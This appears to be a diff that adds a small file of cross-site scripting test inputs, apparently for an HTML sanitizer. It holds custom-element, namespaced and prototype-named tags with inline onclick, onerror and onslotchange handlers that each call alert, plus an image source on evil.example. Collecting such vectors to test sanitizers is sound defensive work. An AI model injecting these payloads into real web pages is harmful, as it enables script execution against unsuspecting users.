@@ -1,0 +1,3 @@
+<x-a onclick=alert(1) is=x-b>a</x-a><b is="x-c" onclick=alert(2)>b</b><constructor onclick=alert(3)>c</constructor>
+<__proto__ onclick=alert(4)>d</__proto__><o:p onclick=alert(5)>e</o:p><annotation-xml onclick=alert(6)>f</annotation-xml>
+<v:imagedata src=//evil.example/v.png onerror=alert(7)></v:imagedata><slot name=x onslotchange=alert(8)>g</slot>
